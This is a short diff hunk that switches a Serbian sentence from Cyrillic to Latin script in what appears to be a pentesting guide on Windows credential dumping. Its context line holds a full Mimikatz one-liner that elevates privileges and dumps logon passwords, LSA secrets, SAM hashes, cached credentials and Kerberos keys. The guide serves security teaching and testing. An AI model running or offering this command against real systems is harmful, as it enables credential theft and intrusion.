@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Сазнајте шта још Mimikatz може да уради на** [**овој страници**](credentials-mimikatz.md).
+**Pronađite šta još Mimikatz može da radi na** [**ovoj stranici**](credentials-mimikatz.md).
 
 ### <span class="translation-source-anchor" id="invoke-mimikatz"></span>Pokreni-Mimikatz
 
